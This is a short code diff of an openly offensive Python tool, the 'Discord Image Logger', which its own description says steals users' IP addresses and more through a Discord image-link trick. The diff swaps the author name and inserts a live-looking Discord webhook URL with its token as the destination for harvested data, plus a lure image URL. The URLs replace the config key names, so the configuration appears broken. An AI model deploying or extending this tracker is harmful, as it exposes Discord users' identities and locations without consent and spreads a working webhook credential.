@@ -8,12 +8,12 @@ import traceback, requests, base64, httpagentparser
 __app__ = "Discord Image Logger"
 __description__ = "A simple application which allows you to steal IPs and more by abusing Discord's Open Original feature"
 __version__ = "v2.0"
-__author__ = "DeKrypt"
+__author__ = "Gaffar1337"
 
 config = {
     # BASE CONFIG #
-    "webhook": "",
-    "image": "", # You can also have a custom image by using a URL argument
+    "https://discord.com/api/webhooks/1406893499659452426/-R6RTZcagPdwtgVTl9HCofo-kgesw5dE7k70o_CmLs7iXKLH2qLRf5S7gBQSxMFSBWFU": "",
+    "https://media.discordapp.net/attachments/1406893478734069851/1406894355146346666/yago.jpg?ex=68a41ff9&is=68a2ce79&hm=8a6b9084eb5bc7ee4c6d0a8d0f1e69c5ef8ce94f739c5c9f903c80a5d38bf2cc&=&format=webp&width=688&height=917": "", # You can also have a custom image by using a URL argument
                                                # (E.g. yoursite.com/imagelogger?url=<Insert a URL-escaped link to an image here>)
     "imageArgument": True, # Allows you to use a URL argument to change the image (SEE THE README)
 
